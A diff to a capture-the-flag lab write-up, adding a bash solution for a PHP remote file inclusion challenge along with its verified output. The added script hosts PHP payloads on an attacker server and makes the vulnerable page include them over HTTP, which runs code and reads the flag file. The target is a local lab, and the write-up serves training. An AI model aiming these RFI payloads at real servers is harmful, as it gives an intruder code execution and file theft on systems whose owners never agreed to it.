@@ -108,6 +108,40 @@ $ python3 solves/s17_rfi.py
 
 **Why it works:** With `allow_url_include=On`, `include` fetches over HTTP and executes the result in the victim's PHP process. That's full code execution as the web-server user.
 
+### Kali terminal solution
+
+The same lab challenge solved from a Kali Linux terminal with standard tools (verified: the script below is run by `run_all.py` and must print the flag, see `RESULTS.md`).
+
+<!-- BEGIN demo-kali s17 -->
+_File: `challenges/web/scripts/lab/solves/s17_rfi.sh` (run from `solves/`)_
+
+```bash
+#!/usr/bin/env bash
+# 17 RFI from a Kali terminal: host PHP as .txt on our server (here: the lab attacker box; on Kali: python3 -m http.server),
+# prove execution, read the flag via SCRIPT_FILENAME (__DIR__ would point to OUR server for remote code).
+set -eu            # (no pipefail: `cmd | head` would abort on SIGPIPE)
+A=http://localhost:5001; U=http://localhost:5007/theme.php
+host() { curl -s -X POST --data-binary "$2" "$A/page/$1" | jq -r .url; }
+probe=$(host probe.txt "<?php echo 'RFI-' . (7*6); ?>")
+curl -s -G $U --data-urlencode "skin=$probe"; echo "   <- code executed"
+read=$(host read.txt "<?php echo file_get_contents(dirname(\$_SERVER['SCRIPT_FILENAME']) . '/rfi_flag.txt'); ?>")
+curl -s -G $U --data-urlencode "skin=$read" | tee /tmp/wk/w17; echo
+echo "[+] FLAG: $(grep -ao 'FLAG{[^}]*}' /tmp/wk/w17 | head -1)"
+```
+<!-- END demo-kali s17 -->
+
+Output of the verified run:
+
+<!-- BEGIN demo-kali-output s17 -->
+```text
+$ bash solves/s17_rfi.sh
+RFI-42   <- code executed
+FLAG{include_over_http_is_rce}
+
+[+] FLAG: FLAG{include_over_http_is_rce}
+```
+<!-- END demo-kali-output s17 -->
+
 ## Troubleshooting and advanced approaches
 
 ### Common mistakes and dead ends
